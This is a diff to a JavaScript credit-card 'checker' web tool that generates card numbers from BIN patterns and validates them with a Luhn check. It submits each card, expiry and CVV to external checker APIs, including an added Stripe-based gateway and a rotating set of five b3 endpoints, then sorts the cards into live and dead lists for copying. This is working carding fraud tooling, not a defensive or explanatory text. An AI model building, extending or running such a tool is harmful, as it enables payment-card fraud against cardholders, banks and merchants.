@@ -34,7 +34,7 @@ document.addEventListener('DOMContentLoaded', () => {
         const yiq = ((r * 299) + (g * 587) + (b * 114)) / 1000;
         return (yiq >= 135) ? '#121212' : '#FFFFFF';
     }
-    
+
     window.getAccentRgb = () => {
         const rgbString = getComputedStyle(root).getPropertyValue('--accent-primary-rgb').trim();
         const [r, g, b] = rgbString.split(',').map(Number);
@@ -95,7 +95,7 @@ function applyTheme(theme) {
 }
 applyTheme(currentTheme);
 if (themeCheckbox) {
-    themeCheckbox.addEventListener('change', function() {
+    themeCheckbox.addEventListener('change', function () {
         const newTheme = this.checked ? 'light' : 'dark';
         applyTheme(newTheme);
         localStorage.setItem('theme', newTheme);
@@ -112,10 +112,11 @@ var totalItems = 0; var testedItems = 0; var liveResultItems = 0; var declinedIt
 toastr.options = { "closeButton": true, "debug": false, "newestOnTop": true, "progressBar": true, "positionClass": "toast-top-right", "preventDuplicates": false, "onclick": null, "showDuration": "300", "hideDuration": "1000", "timeOut": "4000", "extendedTimeOut": "1000", "showEasing": "swing", "hideEasing": "linear", "showMethod": "fadeIn", "hideMethod": "fadeOut" };
 var activeAjaxRequests = [];
 var currentGateForBatch = '';
+var b3GateCounter = 1;
 
 function isValidLuhn(cc) { let s = 0; let a = false; for (let i = cc.length - 1; i >= 0; i--) { let n = parseInt(cc.charAt(i), 10); if (a) { n *= 2; if (n > 9) n -= 9; } s += n; a = !a; } return s % 10 === 0; }
 function getCardDetails(cc) { if ((cc.startsWith("34") || cc.startsWith("37")) && cc.length === 15) return { type: "AMEX", length: 15, cvcLength: 4 }; if (cc.startsWith("4") && (cc.length === 16 || cc.length === 13)) return { type: "Visa", length: cc.length, cvcLength: 3 }; if ((/^5[1-5]/.test(cc) || /^2[2-7]/.test(cc)) && cc.length === 16) return { type: "Mastercard", length: 16, cvcLength: 3 }; if ((cc.startsWith("6011") || cc.startsWith("65") || cc.startsWith("644") || cc.startsWith("645") || cc.startsWith("646") || cc.startsWith("647") || cc.startsWith("648") || cc.startsWith("649")) && cc.length === 16) return { type: "Discover", length: 16, cvcLength: 3 }; return null; }
-function extractValidCCFormat(e) { const t = e.split('\n').filter((e => "" !== e.trim())), o = new Set, n = new Date, s = n.getFullYear(), r = n.getMonth() + 1; return t.forEach((e => { let t = e.replace(/[^0-9]/g, ' ').trim(); const n = t.split(/\s+/).filter((e => e.length > 0)); if (n.length < 3) return; let l = "", i = -1; let c = t.match(/\b(\d{13}|\d{15,16})\b/); if (c) { l = c[0]; const cardParts=l.match(/\d+/g)||[]; const lastPart=cardParts.pop(); if(lastPart){ for(let k=0;k<n.length;k++){ if(n[k].endsWith(lastPart) && n.slice(0,k+1).join('').endsWith(l)){ i=k; break; } } if(i===-1 && n.includes(l)) i = n.indexOf(l); } } else { for (let e = 0; e < n.length - 2; e++) { let t = n.slice(0, e + 1).join(''); if (t.length === 13 || t.length === 15 || t.length === 16) { l = t, i = e; break; } } } if (!l || i === -1) return; const cardDetails = getCardDetails(l); if (!cardDetails || !isValidLuhn(l)) return; const m = i + 1; if (m >= n.length) return; const h = n[m].match(/^(0?[1-9]|1[0-2])$/); if (!h) return; const g = h[1].padStart(2, '0'); const p = m + 1; if (p >= n.length) return; let v; let yearStr = n[p]; if (yearStr.length === 2 && /^\d+$/.test(yearStr)) { v = parseInt(`20${yearStr}`, 10); } else if (yearStr.length === 4 && /^\d+$/.test(yearStr)) { v = parseInt(yearStr, 10); } else { return; } if (isNaN(v) || v < s || v > s + 20) return; if (v === s && parseInt(g) < r) return; let f = `${l}|${g}|${v}`; const k = p + 1; if (k < n.length) { const cvvMatch = n[k].match(/^\d{3,4}$/); if (cvvMatch) { const cvv = cvvMatch[0]; if ((cardDetails.type === "AMEX" && cvv.length === 4) || (cardDetails.type !== "AMEX" && cvv.length === 3)) { f += `|${cvv}`; } } } o.add(f); })), Array.from(o).join('\n') || ""; }
+function extractValidCCFormat(e) { const t = e.split('\n').filter((e => "" !== e.trim())), o = new Set, n = new Date, s = n.getFullYear(), r = n.getMonth() + 1; return t.forEach((e => { let t = e.replace(/[^0-9]/g, ' ').trim(); const n = t.split(/\s+/).filter((e => e.length > 0)); if (n.length < 3) return; let l = "", i = -1; let c = t.match(/\b(\d{13}|\d{15,16})\b/); if (c) { l = c[0]; const cardParts = l.match(/\d+/g) || []; const lastPart = cardParts.pop(); if (lastPart) { for (let k = 0; k < n.length; k++) { if (n[k].endsWith(lastPart) && n.slice(0, k + 1).join('').endsWith(l)) { i = k; break; } } if (i === -1 && n.includes(l)) i = n.indexOf(l); } } else { for (let e = 0; e < n.length - 2; e++) { let t = n.slice(0, e + 1).join(''); if (t.length === 13 || t.length === 15 || t.length === 16) { l = t, i = e; break; } } } if (!l || i === -1) return; const cardDetails = getCardDetails(l); if (!cardDetails || !isValidLuhn(l)) return; const m = i + 1; if (m >= n.length) return; const h = n[m].match(/^(0?[1-9]|1[0-2])$/); if (!h) return; const g = h[1].padStart(2, '0'); const p = m + 1; if (p >= n.length) return; let v; let yearStr = n[p]; if (yearStr.length === 2 && /^\d+$/.test(yearStr)) { v = parseInt(`20${yearStr}`, 10); } else if (yearStr.length === 4 && /^\d+$/.test(yearStr)) { v = parseInt(yearStr, 10); } else { return; } if (isNaN(v) || v < s || v > s + 20) return; if (v === s && parseInt(g) < r) return; let f = `${l}|${g}|${v}`; const k = p + 1; if (k < n.length) { const cvvMatch = n[k].match(/^\d{3,4}$/); if (cvvMatch) { const cvv = cvvMatch[0]; if ((cardDetails.type === "AMEX" && cvv.length === 4) || (cardDetails.type !== "AMEX" && cvv.length === 3)) { f += `|${cvv}`; } } } o.add(f); })), Array.from(o).join('\n') || ""; }
 
 function updateStats() {
     $('.counters .counter.live .counter-value.aprovadas').text(liveResultItems);
@@ -141,11 +142,11 @@ function updateCardListCount() {
     const ta = $('#input-list');
     let count = 0;
     if (ta.length) {
-         const currentListContent = ta.val().trim();
-         if (currentListContent !== "") {
+        const currentListContent = ta.val().trim();
+        if (currentListContent !== "") {
             const validatedContentForCount = extractValidCCFormat(currentListContent);
             count = validatedContentForCount ? validatedContentForCount.split('\n').length : 0;
-         }
+        }
     }
     $('.cardlist').text(count);
 }
@@ -205,14 +206,17 @@ function checkItem(currentItem, gateForThisItem) {
     if (gateForThisItem === "rnd_cc_gateway") {
         apiUrl = `https://chkr-api.vercel.app/api/check?cc=${currentItem}`;
     } else if (gateForThisItem === "b3_cc_gateway") {
-        apiUrl = `https://checker-lake.vercel.app/api/check?card=${currentItem}`;
+        apiUrl = `https://b3-checker.vercel.app/check${b3GateCounter}?card=${currentItem}`;
+        b3GateCounter = (b3GateCounter % 5) + 1; // Rotates 1, 2, 3, 4, 5, 1...
+    } else if (gateForThisItem === "stripe_cc_gateway") {
+        apiUrl = `https://stripe-rouge-five.vercel.app/api/check?card=${currentItem}`;
     } else {
         handleCheckError(currentItem, "UNKNOWN GATEWAY SELECTED");
         finishCheckItem(currentItem);
         return;
     }
 
-    
+
     const xhr = $.ajax({
         url: apiUrl,
         type: requestType,
@@ -220,15 +224,15 @@ function checkItem(currentItem, gateForThisItem) {
     });
     xhr.currentItemForAbort = currentItem;
     activeAjaxRequests.push(xhr);
-    xhr.done(function(res) {
+    xhr.done(function (res) {
         if (stopped) return;
         handleApiResponse(currentItem, res);
-    }).fail(function(jqXHR, textStatus, errorThrown) {
+    }).fail(function (jqXHR, textStatus, errorThrown) {
         if (stopped) return;
         let errorMsg = `REQUEST FAILED: ${textStatus}`;
         if (errorThrown) errorMsg += ` - ${errorThrown}`;
         handleCheckError(currentItem, errorMsg);
-    }).always(function() {
+    }).always(function () {
         if (stopped) return;
         const index = activeAjaxRequests.findIndex(req => req === xhr);
         if (index > -1) activeAjaxRequests.splice(index, 1);
@@ -253,13 +257,19 @@ function handleApiResponse(card, response) {
             // If response.status is "Unknown" or anything else not explicitly handled,
             // isLive and isDeclined remain false, causing it to fall into the final 'else' block for unknown.
         } else if (currentGateForBatch === "b3_cc_gateway") {
-            if (response && response.is_approved === false && response.status === "DECLINED") {
+            if (response && response.status === "DECLINED") {
                 isDeclined = true;
             } else if (response && response.is_approved === true) {
                 isLive = true;
             }
             // If response.status is "UNKNOWN" or anything else not explicitly handled,
             // isLive and isDeclined remain false, causing it to fall into the final 'else' block for unknown.
+        } else if (currentGateForBatch === "stripe_cc_gateway") {
+            if (response && response.message === "Payment method added successfully") {
+                isLive = true;
+            } else if (response && response.message === "Payment declined") {
+                isDeclined = true;
+            }
         }
         // If currentGateForBatch is unknown, isLive and isDeclined remain false,
         // causing it to fall into the final 'else' block for unknown.
@@ -270,7 +280,7 @@ function handleApiResponse(card, response) {
             const liveEntry = $('#lista_aprovadas').children().last();
             liveEntry.css({ backgroundColor: 'var(--status-live-light)' });
             setTimeout(() => liveEntry.css({ backgroundColor: '' }), 1000);
-            try { audio.play().catch(()=>{}); } catch(e) {}
+            try { audio.play().catch(() => { }); } catch (e) { }
         } else if (isDeclined) {
             declinedItems++;
             $('#lista_reprovadas').append(`<div class="declined-entry">${displayCard}</div>`);
@@ -303,8 +313,8 @@ function finishCheckItem(card) {
     let delay = 150; // Default delay
     if (currentGateForBatch === "rnd_cc_gateway") {
         delay = 2000; // 3 seconds
-    } else if (currentGateForBatch === "b3_cc_gateway") {
-        delay = 17000; // 17 seconds
+    } else if (currentGateForBatch === "b3_cc_gateway" || currentGateForBatch === "stripe_cc_gateway") {
+        delay = 3000; // 3 seconds
     }
     setTimeout(processQueue, delay);
 }
@@ -360,7 +370,12 @@ function generate() {
     const bins = binsRaw.split(';').map(p => p.trim().replace(/[^0-9xX]/gi, '')).filter(p => p && p.replace(/[xX]/g, '').length >= 4);
     if (bins.length === 0) { toastr.error("NO VALID BIN PATTERNS (MIN 4 DIGITS)."); binIn.focus(); return; }
     const specCVV = cvvIn.val().trim();
-    const qty = Math.min(Math.max(1, parseInt(String(qtyIn.val() || '10').replace(/[^0-9]/g,''), 10) || 10), 5000);
+    let qtyVal = qtyIn.val().trim();
+    if (qtyVal === "") {
+        qtyVal = '10';
+        qtyIn.val('10');
+    }
+    const qty = Math.min(Math.max(1, parseInt(String(qtyVal).replace(/[^0-9]/g, ''), 10) || 10), 5000);
     qtyIn.val(qty);
     const selMo = moSel.val();
     const selYr = yrSel.val();
@@ -369,7 +384,7 @@ function generate() {
     let attempts = 0;
     const maxAttempts = qty * 15;
     genBtn.prop('disabled', true).html('<i class="fas fa-spinner fa-spin"></i> GENERATING...');
-    
+
     setTimeout(() => {
         try {
             while (totalGen < qty && attempts < maxAttempts) {
@@ -381,14 +396,14 @@ function generate() {
                     let generatedCardInfo = getCardDetails(card);
                     let isGeneratedAmex = generatedCardInfo && generatedCardInfo.type === "AMEX";
                     let { month: mo, year: yr } = ensureFutureDate(selMo, selYr);
-                    
+
                     let cvv;
                     if (specCVV) {
                         cvv = cleanGenCVV(specCVV, isGeneratedAmex);
                     } else {
                         cvv = genRndCVV(isGeneratedAmex);
                     }
-                    
+
                     generatedList += `${card}|${mo}|${yr}|${cvv}\n`;
                     totalGen++;
                 }
@@ -402,12 +417,12 @@ function generate() {
                     localStorage.setItem('inputValue', cleanedGenerated);
                     toastr.success(`${cleanedGenerated.split('\n').length} CARDS GENERATED!`);
                 } else {
-                     localStorage.setItem('inputValue', '');
-                     toastr.warning("GENERATED CARDS WERE INVALID.", "WARNING");
+                    localStorage.setItem('inputValue', '');
+                    toastr.warning("GENERATED CARDS WERE INVALID.", "WARNING");
                 }
             } else if (totalGen === 0 && attempts >= maxAttempts) {
-                   toastr.error("CARD GENERATION FAILED.");
-                   localStorage.setItem('inputValue', '');
+                toastr.error("CARD GENERATION FAILED.");
+                localStorage.setItem('inputValue', '');
             }
         } catch (error) {
             console.error("Generation error:", error);
@@ -421,37 +436,74 @@ function generate() {
         }
     }, 10);
 }
-function cleanAndValidateQuantity(val) { let num = parseInt(String(val).replace(/[^0-9]/g, ''), 10); if (isNaN(num) || num < 1) return '10'; if (num > 5000) num = 5000; return String(num); }
+function cleanAndValidateQuantity(val) {
+    if (val === '') return '';
+    let num = parseInt(String(val).replace(/[^0-9]/g, ''), 10);
+    if (isNaN(num) || num < 1) return '10';
+    if (num > 5000) num = 5000;
+    return String(num);
+}
 
 function copyToClipboardHelper(textToCopy, buttonElement) {
-     if (!textToCopy) { toastr.info("NOTHING TO COPY!"); return; }
-     navigator.clipboard.writeText(textToCopy).then(() => {
-         let originalHtml = $(buttonElement).html();
-         $(buttonElement).html('<i class="fas fa-check"></i> COPIED!');
-         setTimeout(() => { $(buttonElement).html(originalHtml); }, 1500);
-         toastr.success("COPIED TO CLIPBOARD!");
-     }, (err) => {
-         toastr.error("FAILED TO COPY."); console.error("Clipboard error:", err);
-         try {
-            const ta = document.createElement("textarea"); ta.value = textToCopy; ta.style.position = "fixed";
-            document.body.appendChild(ta); ta.focus(); ta.select(); document.execCommand('copy'); document.body.removeChild(ta);
-            let originalHtml = $(buttonElement).html(); $(buttonElement).html('<i class="fas fa-check"></i> COPIED!');
-            setTimeout(() => { $(buttonElement).html(originalHtml); }, 1500);
-            toastr.success("COPIED (FALLBACK)!");
-         } catch (fallbackErr) { console.error("Fallback copy error:", fallbackErr); toastr.error("COPY FAILED."); }
-     });
- }
-function getTextFromDivWithNewlines(elementId){
+    if (!textToCopy) {
+        toastr.info("NOTHING TO COPY!");
+        return;
+    }
+
+    const originalHtml = $(buttonElement).html();
+
+    const showSuccess = () => {
+        $(buttonElement).html('<i class="fas fa-check"></i> COPIED!');
+        setTimeout(() => { $(buttonElement).html(originalHtml); }, 1500);
+        toastr.success("COPIED TO CLIPBOARD!");
+    };
+
+    if (navigator.clipboard && navigator.clipboard.writeText) {
+        navigator.clipboard.writeText(textToCopy).then(() => {
+            showSuccess();
+        }).catch(err => {
+            console.error("Clipboard API error:", err);
+            fallbackCopy(textToCopy, buttonElement, showSuccess);
+        });
+    } else {
+        fallbackCopy(textToCopy, buttonElement, showSuccess);
+    }
+}
+
+function fallbackCopy(textToCopy, buttonElement, callback) {
+    try {
+        const ta = document.createElement("textarea");
+        ta.value = textToCopy;
+        ta.style.position = "fixed";
+        ta.style.left = "-9999px";
+        ta.style.top = "0";
+        document.body.appendChild(ta);
+        ta.focus();
+        ta.select();
+        const successful = document.execCommand('copy');
+        document.body.removeChild(ta);
+        if (successful) {
+            callback();
+        } else {
+            toastr.error("COPY FAILED.");
+        }
+    } catch (fallbackErr) {
+        console.error("Fallback copy error:", fallbackErr);
+        toastr.error("COPY FAILED.");
+    }
+}
+function getTextFromDivWithNewlines(elementId) {
     let cardLines = [];
-    $(`#${elementId} > div[class$="-entry"]`).each(function() {
-        let fullText = $(this).text().trim();
-         let cardPart = fullText.split(' - ')[0].trim();
-         if (cardPart && cardPart.includes('|')) cardLines.push(cardPart);
-         else if (cardPart) cardLines.push(cardPart);
+    $(`#${elementId} > div[class$="-entry"]`).each(function () {
+        let $this = $(this).clone(); // Clone to avoid modifying the original
+        $this.find('.badge').remove(); // Remove "ERROR" or other badges
+        let fullText = $this.text().replace(/\s\s+/g, ' ').trim();
+        let cardPart = fullText.split(' - ')[0].trim();
+        if (cardPart) cardLines.push(cardPart);
     });
     return cardLines.join('\n').trim();
 }
-function copyGeneratedList(){
+function copyGeneratedList() {
     const ta = document.getElementById('input-list');
     const btn = document.getElementById('copyGenBtn');
     if (!ta || !ta.value) return toastr.info("NO GENERATED LIST TO COPY!");
@@ -469,7 +521,7 @@ function enableInputs() {
     const selGate = $('#gate').val();
     $("#delay-timer-display").hide(); // Hide timer when inputs are enabled (not checking)
 
-    if(stopped) {
+    if (stopped) {
         $("#btn-start").prop("disabled", false);
         $("#btn-stop").prop("disabled", true);
     } else {
@@ -487,7 +539,7 @@ function resetApplication(elements) {
 
     $('#lista_aprovadas, #lista_reprovadas, #lista_unknown').empty();
     liveResultItems = 0; declinedItems = 0; unknownItems = 0; errorItems = 0; totalItems = 0; testedItems = 0;
-    
+
     const keysToRemove = [
         'themeAccentColor', 'theme', 'gateValue', 'binValue',
         'gencvvValue', 'genqtyValue', 'monthValue', 'yearValue',
@@ -499,29 +551,29 @@ function resetApplication(elements) {
     elements.cvvIn.val('');
     elements.qtyIn.val('10');
     elements.inputList.val('');
-    
+
     elements.moIn.val('Random');
     elements.yrIn.val('Random');
     elements.gate.val('rnd_cc_gateway');
     elements.checkerSpeed.val('1');
 
-    
+
     // Explicitly find and call the globally scoped functions
-    window.applyTheme('dark'); 
+    window.applyTheme('dark');
     window.applyAccentColor('#0000FF');
-    
+
     updateStats();
     updateCardListCount();
     updateConditionalInputs();
-    
+
     if (typeof createSnakes === 'function') {
         createSnakes();
     }
-    
+
     toastr.success("Application has been reset to default.", "RESET COMPLETE");
 }
 
-$(document).ready(function() {
+$(document).ready(function () {
     const background = document.querySelector('.background');
     for (let i = 0; i < 15; i++) {
         const size = Math.floor(Math.random() * 120) + 30;
@@ -529,7 +581,7 @@ $(document).ready(function() {
         const top = Math.random() * 100;
         const duration = Math.floor(Math.random() * 15) + 15;
         const delay = Math.random() * 15;
-        
+
         const box = document.createElement('div');
         box.className = 'box';
         box.style.width = `${size}px`;
@@ -538,25 +590,25 @@ $(document).ready(function() {
         box.style.top = `${top}%`;
         box.style.animationDuration = `${duration}s`;
         box.style.animationDelay = `${delay}s`;
-        
+
         background.appendChild(box);
     }
-    
+
     const canvas = document.getElementById('canvas');
     const ctx = canvas.getContext('2d');
-    
+
     function resizeCanvas() {
         canvas.width = window.innerWidth;
         canvas.height = window.innerHeight;
     }
-    
+
     resizeCanvas();
     window.addEventListener('resize', resizeCanvas);
-    
+
     const snakes = [];
     const snakeCount = 7;
-    
-    window.createSnakes = function() {
+
+    window.createSnakes = function () {
         snakes.length = 0;
         const accentRgb = window.getAccentRgb();
         if (!accentRgb || !accentRgb.r) return;
@@ -575,51 +627,51 @@ $(document).ready(function() {
             });
         }
     }
-    
+
     function drawSnakes() {
         if (snakes.length === 0) window.createSnakes();
         ctx.clearRect(0, 0, canvas.width, canvas.height);
-        
+
         snakes.forEach(snake => {
             snake.angle += snake.angleSpeed;
             snake.x += Math.cos(snake.angle) * snake.speed;
             snake.y += Math.sin(snake.angle) * snake.speed;
-            
+
             if (snake.x < 0) snake.x = canvas.width;
             if (snake.x > canvas.width) snake.x = 0;
             if (snake.y < 0) snake.y = canvas.height;
             if (snake.y > canvas.height) snake.y = 0;
-            
+
             snake.points.unshift({ x: snake.x, y: snake.y });
-            
+
             if (snake.points.length > snake.length) {
                 snake.points.pop();
             }
-            
+
             ctx.beginPath();
             if (snake.points[0]) {
-               ctx.moveTo(snake.points[0].x, snake.points[0].y);
+                ctx.moveTo(snake.points[0].x, snake.points[0].y);
             }
-            
+
             for (let i = 1; i < snake.points.length; i++) {
                 ctx.lineTo(snake.points[i].x, snake.points[i].y);
             }
-            
+
             ctx.strokeStyle = snake.color;
             ctx.lineWidth = snake.width;
             ctx.lineCap = 'round';
             ctx.lineJoin = 'round';
             ctx.stroke();
-            
+
             ctx.beginPath();
             ctx.arc(snake.x, snake.y, snake.width * 2, 0, Math.PI * 2);
             ctx.fillStyle = snake.color;
             ctx.fill();
         });
-        
+
         requestAnimationFrame(drawSnakes);
     }
-    
+
     drawSnakes();
 
     const elements = {
@@ -630,6 +682,7 @@ $(document).ready(function() {
         gateCreditsDisplay: $('#gate-credits-display'), liveList: $('#lista_aprovadas'),
         declinedList: $('#lista_reprovadas'), unknownList: $('#lista_unknown'),
         copyLiveBtn: $('.btn-copy-live'), clearDeclinedBtn: $('.btn-trash'), copyUnknownBtn: $('.btn-copy-unknown'),
+        copyDeadBtn: $('.btn-copy-dead'),
         checkerSpeed: $('#checker-speed'),
         resetBtn: $('#resetDataBtn'),
         delayTimerDisplay: $('#delay-timer-display')
@@ -644,7 +697,7 @@ $(document).ready(function() {
     const savedList = localStorage.getItem('inputValue') || '';
     if (savedList) elements.inputList.val(extractValidCCFormat(savedList));
     elements.checkerSpeed.val(localStorage.getItem('checkerSpeedValue') || '1');
-    elements.checkerSpeed.on('change', function() {
+    elements.checkerSpeed.on('change', function () {
         localStorage.setItem('checkerSpeedValue', $(this).val());
     });
     updateCardListCount();
@@ -656,26 +709,27 @@ $(document).ready(function() {
         elements.delayTimerDisplay.hide(); // Hide timer by default
 
         const icons = {
-            'rnd_cc_gateway': 'https://cdn-icons-png.flaticon.com/512/1040/1040230.png', // Example icon for RND
-            'b3_cc_gateway': 'https://cdn-icons-png.flaticon.com/512/1040/1040230.png' // Example icon for B3
+            'rnd_cc_gateway': 'https://cdn-icons-png.flaticon.com/512/1040/1040230.png',
+            'b3_cc_gateway': 'https://cdn-icons-png.flaticon.com/512/1040/1040230.png',
+            'stripe_cc_gateway': 'https://cdn-icons-png.flaticon.com/512/1040/1040230.png'
         };
-        
-        let creditText = `API GATEWAYS: ＶＥＮＥＸ 新ドラゴン`;
+
+        let creditText = `bbinl cc checker`;
 
         elements.gateCreditsDisplay.html(creditText).show();
         elements.paymentIcon.attr('src', icons[selGate] || icons['rnd_cc_gateway']);
     };
     updateConditionalInputs();
 
-    elements.gate.on('change', function() {
+    elements.gate.on('change', function () {
         localStorage.setItem('gateValue', $(this).val());
         updateConditionalInputs();
     });
-    elements.binIn.on('input', function() {
+    elements.binIn.on('input', function () {
         localStorage.setItem('binValue', $(this).val());
         elements.cvvIn.trigger('input');
     });
-    elements.cvvIn.on('input', function() {
+    elements.cvvIn.on('input', function () {
         const binVal = elements.binIn.val().trim();
         let isAmexForCVV = false;
         if (binVal.startsWith('34') || binVal.startsWith('37')) {
@@ -684,13 +738,21 @@ $(document).ready(function() {
         $(this).val(cleanGenCVV($(this).val(), isAmexForCVV));
         localStorage.setItem('gencvvValue', $(this).val());
     });
-    elements.qtyIn.on('input change', function() {
-        $(this).val(cleanAndValidateQuantity($(this).val()));
+    elements.qtyIn.on('input', function () {
         localStorage.setItem('genqtyValue', $(this).val());
     });
-    elements.moIn.on('change', function() { localStorage.setItem('monthValue', $(this).val()); });
-    elements.yrIn.on('change', function() { localStorage.setItem('yearValue', $(this).val()); });
-    elements.inputList.on('input paste', function() {
+    elements.qtyIn.on('change', function () {
+        const validated = cleanAndValidateQuantity($(this).val());
+        if (validated === '') {
+            $(this).val('10');
+        } else {
+            $(this).val(validated);
+        }
+        localStorage.setItem('genqtyValue', $(this).val());
+    });
+    elements.moIn.on('change', function () { localStorage.setItem('monthValue', $(this).val()); });
+    elements.yrIn.on('change', function () { localStorage.setItem('yearValue', $(this).val()); });
+    elements.inputList.on('input paste', function () {
         const el = this;
         const originalVal = el.value;
         setTimeout(() => {
@@ -701,12 +763,12 @@ $(document).ready(function() {
             const currentVal = $(el).val();
             const convertedContent = extractValidCCFormat(currentVal);
             if (currentVal !== convertedContent) {
-                 $(el).val(convertedContent);
-                 if (originalVal.length > convertedContent.length + 5 && convertedContent.length > 0) {
-                     toastr.info("INVALID FORMATS CONVERTED/REMOVED.", "LIST CLEANED", { timeOut: 1500 });
-                 } else if (originalVal.length > 0 && convertedContent.length === 0 && originalVal !== "") {
-                     toastr.info("NO VALID CARDS FOUND AFTER PARSING.", "LIST CLEANED", { timeOut: 1500 });
-                 }
+                $(el).val(convertedContent);
+                if (originalVal.length > convertedContent.length + 5 && convertedContent.length > 0) {
+                    toastr.info("INVALID FORMATS CONVERTED/REMOVED.", "LIST CLEANED", { timeOut: 1500 });
+                } else if (originalVal.length > 0 && convertedContent.length === 0 && originalVal !== "") {
+                    toastr.info("NO VALID CARDS FOUND AFTER PARSING.", "LIST CLEANED", { timeOut: 1500 });
+                }
             }
             localStorage.setItem('inputValue', convertedContent);
             updateCardListCount();
@@ -716,8 +778,8 @@ $(document).ready(function() {
 
     elements.genBtn.on('click', generate);
     elements.copyGenBtn.on('click', copyGeneratedList);
-    
-    elements.resetBtn.on('click', function() {
+
+    elements.resetBtn.on('click', function () {
         Swal.fire({
             title: 'RESET ALL SETTINGS?',
             text: "THIS WILL CLEAR ALL INPUTS, RESULTS, AND RESTORE DEFAULT SETTINGS (INCLUDING THEME AND COLORS). THIS ACTION CANNOT BE UNDONE.",
@@ -733,56 +795,66 @@ $(document).ready(function() {
         });
     });
 
-    elements.startBtn.on('click', function() {
-         if (!stopped) { toastr.warning("CHECKER IS ALREADY RUNNING."); return; }
-         let listContent = elements.inputList.val().trim();
-         listContent = extractValidCCFormat(listContent);
-         if (!listContent) {
-             toastr.warning("NO VALID CARDS TO CHECK.", "INPUT ERROR");
-             elements.inputList.focus().val('');
-             updateCardListCount();
-             return;
-         }
-         elements.inputList.val(listContent);
-         updateCardListCount();
+    elements.startBtn.on('click', function () {
+        if (!stopped) { toastr.warning("CHECKER IS ALREADY RUNNING."); return; }
+        let listContent = elements.inputList.val().trim();
+        listContent = extractValidCCFormat(listContent);
+        if (!listContent) {
+            toastr.warning("NO VALID CARDS TO CHECK.", "INPUT ERROR");
+            elements.inputList.focus().val('');
+            updateCardListCount();
+            return;
+        }
+        elements.inputList.val(listContent);
+        updateCardListCount();
 
-         maxThreads = parseInt(elements.checkerSpeed.val(), 10) || 1;
+        maxThreads = parseInt(elements.checkerSpeed.val(), 10) || 1;
 
-         currentGateForBatch = elements.gate.val();
-         // No specific input validation needed for new API gateways beyond card list itself
-         // Removed old gateway specific input validation
+        currentGateForBatch = elements.gate.val();
 
-         processingQueue = listContent.split('\n').filter(Boolean).slice();
-         totalItems = processingQueue.length;
-         testedItems = 0;
-         if ($("#lista_reprovadas > div").length > 0) $("#lista_reprovadas").empty();
-         if ($("#lista_unknown > div").length > 0) $("#lista_unknown").empty();
-         declinedItems = 0;
-         unknownItems = 0;
-         errorItems = 0;
-         activeThreads = 0;
-         stopped = false;
-         updateStats();
-         toastr.info(`STARTING CHECK FOR ${totalItems} CARDS VIA ${$('#gate option:selected').text()}...`);
-         $("#checker-status").attr("class", "badge-venex badge-info").html('<i class="fas fa-cog fa-spin"></i> STARTING CHECK...');
-         
-         if (currentGateForBatch === "b3_cc_gateway") {
-            elements.delayTimerDisplay.show().text(`NEXT CHECK IN: 17s`);
-         } else {
+        let batchCards = listContent.split('\n').filter(Boolean);
+        let limit = 50; // Default limit
+        if (currentGateForBatch === "b3_cc_gateway") limit = 30;
+        else if (currentGateForBatch === "stripe_cc_gateway") limit = 50;
+
+        if (batchCards.length > limit) {
+            toastr.warning(`GATEWAY LIMIT: ONLY FIRST ${limit} CARDS WILL BE CHECKED.`, "LIMIT REACHED");
+            batchCards = batchCards.slice(0, limit);
+            elements.inputList.val(batchCards.join('\n'));
+            updateCardListCount();
+        }
+
+        processingQueue = batchCards.slice();
+        totalItems = processingQueue.length;
+        testedItems = 0;
+        if ($("#lista_reprovadas > div").length > 0) $("#lista_reprovadas").empty();
+        if ($("#lista_unknown > div").length > 0) $("#lista_unknown").empty();
+        declinedItems = 0;
+        unknownItems = 0;
+        errorItems = 0;
+        activeThreads = 0;
+        stopped = false;
+        updateStats();
+        toastr.info(`STARTING CHECK FOR ${totalItems} CARDS VIA ${$('#gate option:selected').text()}...`);
+        $("#checker-status").attr("class", "badge-venex badge-info").html('<i class="fas fa-cog fa-spin"></i> STARTING CHECK...');
+
+        if (currentGateForBatch === "b3_cc_gateway" || currentGateForBatch === "stripe_cc_gateway") {
+            elements.delayTimerDisplay.show().text(`NEXT CHECK IN: 3s`);
+        } else {
             elements.delayTimerDisplay.hide();
-         }
+        }
 
-         disableInputs();
-         processQueue();
+        disableInputs();
+        processQueue();
     });
 
-    elements.stopBtn.on('click', function() {
-         if (stopped) return;
-         stopped = true;
-         processingQueue = [];
-         currentGateForBatch = '';
+    elements.stopBtn.on('click', function () {
+        if (stopped) return;
+        stopped = true;
+        processingQueue = [];
+        currentGateForBatch = '';
         if (activeAjaxRequests.length > 0) {
-            toastr.warning("STOPPING... CANCELLING REQUESTS.", "PROCESSING", {timeOut: 2000});
+            toastr.warning("STOPPING... CANCELLING REQUESTS.", "PROCESSING", { timeOut: 2000 });
             console.log(`STOPPING. ABORTING ${activeAjaxRequests.length} REQUESTS.`);
         }
         [...activeAjaxRequests].forEach(req => {
@@ -792,15 +864,15 @@ $(document).ready(function() {
         activeAjaxRequests = [];
 
         setTimeout(() => {
-             activeThreads = 0;
-             $("#checker-status").attr("class", "badge-venex badge-secondary").html('<i class="fas fa-stop"></i> STOPPED.');
-             toastr.info("CHECKER STOPPED. REQUESTS CANCELLED.");
-             enableInputs();
-             updateStats();
+            activeThreads = 0;
+            $("#checker-status").attr("class", "badge-venex badge-secondary").html('<i class="fas fa-stop"></i> STOPPED.');
+            toastr.info("CHECKER STOPPED. REQUESTS CANCELLED.");
+            enableInputs();
+            updateStats();
         }, 500);
     });
 
-    elements.cleanAllBtn.on('click', function() {
+    elements.cleanAllBtn.on('click', function () {
         Swal.fire({
             title: 'CLEAR ALL RESULTS?',
             text: "THIS CLEARS ALL CHECKER RESULTS AND COUNTERS.",
@@ -820,8 +892,10 @@ $(document).ready(function() {
             }
         })
     });
-    elements.copyLiveBtn.on('click', function() { var listContent = getTextFromDivWithNewlines('lista_aprovadas'); copyToClipboardHelper(listContent, this); });
-    elements.clearDeclinedBtn.on('click', function() {
+    elements.copyLiveBtn.on('click', function () { var listContent = getTextFromDivWithNewlines('lista_aprovadas'); copyToClipboardHelper(listContent, this); });
+    elements.copyDeadBtn.on('click', function () { var listContent = getTextFromDivWithNewlines('lista_reprovadas'); copyToClipboardHelper(listContent, this); });
+    elements.copyUnknownBtn.on('click', function () { var listContent = getTextFromDivWithNewlines('lista_unknown'); copyToClipboardHelper(listContent, this); });
+    elements.clearDeclinedBtn.on('click', function () {
         Swal.fire({
             title: 'CLEAR DEAD/ERRORS?',
             text: "CLEARS ONLY DEAD/ERROR LIST AND COUNTER.",
